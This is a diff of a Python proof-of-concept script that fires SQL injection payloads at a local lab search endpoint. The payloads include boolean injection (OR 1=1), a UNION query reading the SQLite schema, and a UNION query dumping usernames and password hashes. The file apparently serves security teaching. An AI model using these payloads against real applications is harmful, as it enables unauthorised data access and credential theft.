@@ -1,66 +1,123 @@
-"""Proof of concept: SQL injection against the lab search endpoint.
 
-Run the lab first (vulnerable_app.py), then:  python sqli_poc.py
+"""
+Proof of concept: SQL injection against the local lab search endpoint.
+
+Run the lab first:
+    python vulnerable_app.py
+
+Then run:
+    python sqli_poc.py
+
+Only connects to the local lab server (127.0.0.1:8200).
 """
 
+import http.client
 import json
-import urllib.error
 import urllib.parse
-import urllib.request
 
-BASE = "http://127.0.0.1:8200/search?q="
+HOST = "127.0.0.1"
+PORT = 8200
+BASE_PATH = "/search?q="
 
 
 def get(payload: str):
-    url = BASE + urllib.parse.quote(payload, safe="")
+    """Send a request to the local SQL injection lab."""
+
+    conn = None
+
     try:
-        with urllib.request.urlopen(url, timeout=5) as resp:
-            return resp.status, json.loads(resp.read())
-    except urllib.error.HTTPError as err:
-        return err.code, json.loads(err.read())
+        encoded_payload = urllib.parse.quote(payload, safe="")
+        path = BASE_PATH + encoded_payload
+
+        conn = http.client.HTTPConnection(
+            HOST,
+            PORT,
+            timeout=5
+        )
+
+        conn.request(
+            "GET",
+            path,
+            headers={"Accept": "application/json"}
+        )
+
+        resp = conn.getresponse()
+        data = resp.read(1024 * 1024)
+
+        try:
+            body = json.loads(data.decode("utf-8"))
+        except (json.JSONDecodeError, UnicodeDecodeError):
+            body = {"error": "Invalid JSON response"}
+
+        return resp.status, body
+
+    except (OSError, http.client.HTTPException) as exc:
+        return None, {"error": str(exc)}
+
+    finally:
+        if conn is not None:
+            conn.close()
 
 
 def show(title: str, payload: str, note: str) -> None:
+    """Display the response from the lab."""
+
     status, body = get(payload)
+
     print(f"\n--- {title} ---")
     print(f"payload sent : {payload!r}")
     print(f"note         : {note}")
     print(f"HTTP status  : {status}")
+
     if "rows" in body:
-        print(f"SQL run      : {body['query']}")
+        print(f"query        : {body.get('query')}")
+
         for row in body["rows"]:
-            print(f"  row        : {row}")
+            
+            print(f"row          : {row}")
+
     else:
-        print(f"SQL run      : {body.get('query')}")
-        print(f"error        : {body.get('error')}")
+        print(f"error        : {body.get('error', 'Unknown error')}")
 
 
 def main() -> None:
+    print("=" * 55)
+    print("       LOCAL SQL INJECTION SECURITY LAB")
+    print("=" * 55)
+
     show(
         "1. Normal search (baseline)",
         "Bank",
-        "Should return only alice's 'Bank' entry. This is what a normal user sees.",
+        "Searches for the Bank entry."
     )
+
     show(
-        "2. Break the SQL with a single quote",
+        "2. Single quote test",
         "'",
-        "A syntax error in the response proves user input reaches the SQL parser.",
+        "Tests how the application handles special SQL characters."
     )
+
     show(
-        "3. Boolean injection: read other users' data",
+        "3. Boolean injection test",
         "x' OR 1=1 --",
-        "Closes the string, adds OR 1=1, comments out the rest. Returns bob's entries too.",
+        "Tests whether user input can alter SQL query logic."
     )
+
     show(
-        "4. UNION injection: dump the schema",
+        "4. UNION injection test",
         "zzz' UNION SELECT 1, name, sql FROM sqlite_master --",
-        "Reads table definitions from SQLite's internal table.",
+        "Tests whether database metadata can be accessed."
     )
+
     show(
-        "5. UNION injection: steal password hashes",
+        "5. Password hash exposure test",
         "zzz' UNION SELECT id, username, password_hash FROM users --",
-        "Reads the users table. In the real app this would be the login hash table.",
+        "Tests whether unauthorized user-table data can be accessed."
     )
+
+    print("\n" + "=" * 55)
+    print("SQL injection lab tests completed.")
+    print("=" * 55)
 
 
 if __name__ == "__main__":
